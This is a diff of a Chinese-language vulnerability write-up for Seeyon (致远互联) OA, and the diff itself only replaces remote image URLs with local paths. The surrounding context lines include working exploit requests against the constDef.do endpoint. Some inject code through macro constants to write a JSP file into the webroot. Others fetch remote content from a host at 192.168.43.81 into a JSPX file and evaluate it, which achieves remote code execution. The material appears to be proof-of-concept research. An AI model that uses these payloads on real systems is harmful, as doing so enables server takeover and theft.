@@ -14,7 +14,7 @@ app="致远互联-OA"
 /seeyon/constDef.do?method=newConstDef&constKey=demo&constDefine=1&constDescription=123&constType=4
 ```
 
-![img](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202407222340048.png)
+![img](images/Cvzez202407222340048.png)
 
 可以通过如下接口查看常量是否新建完成。
 
@@ -22,7 +22,7 @@ app="致远互联-OA"
 /seeyon/ajax.do?method=ajaxAction&managerName=constDefManager&rnd=123123123&managerMethod=listPage&arguments=%5B%7B%22page%22%3A1%2C%22size%22%3A20%7D%2C%7B%7D%5D
 ```
 
-![img](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202407222340957.png)
+![img](images/mRTZx202407222340957.png)
 
 再新建一个常量，constType值为4表示常量类型为宏替换，在constDefine(常量定义)中引用常量demo，构造闭合造成代码执行。
 
@@ -30,9 +30,9 @@ app="致远互联-OA"
 /seeyon/constDef.do?method=newConstDef&constKey=asdasd&constDefine=$demo%20%22;new%20File(%22../webapps/ROOT/1111.jsp%22).write(new%20String(Base64.getDecoder().decode(%22PCVvdXQucHJpbnRsbigiMjEzMjEzIik7JT4=%22)));%22&constDescription=123&constType=4
 ```
 
-![img](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202407222341930.png)
+![img](images/jJ0PV202407222341930.png)
 
-![img](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202407222342108.png)
+![img](images/4ID0q202407222342108.png)
 
 
 
@@ -55,7 +55,7 @@ Content-Length: 545
 method=newConstDef&constKey=uddd1&constDefine=new+File('../webapps/ROOT/test.jspx')+<<+new+URL('http%3a//192.168.43.81%3a18080/123.txt').text&constType=2
 ```
 
-![image-20240723205434737](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202407232054812.png)
+![image-20240723205434737](images/GdhN4202407232054812.png)
 
 *** Step2：***
 
@@ -74,7 +74,7 @@ Content-Length: 89
 method=newConstDef&constKey=runtime1c2345accaccc&constDefine=evaluate+$uddd1&constType=3
 ```
 
-![image-20240723205550158](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202407232055225.png)
+![image-20240723205550158](images/ObrB6202407232055225.png)
 
 **Step3：**
 
@@ -93,7 +93,7 @@ Content-Length: 35
 method=listConstDef&page=1&rows=100
 ```
 
-![image-20240723205641905](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202407232056968.png)
+![image-20240723205641905](images/m5TCc202407232056968.png)
 
 
 
@@ -152,7 +152,7 @@ Content-Type: Image/x-zip-compressed
 -----------------------------1416682316313--
 ```
 
-![image-20240723205817934](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202407232058005.png)
+![image-20240723205817934](images/DPMos202407232058005.png)
 
 Step2
 
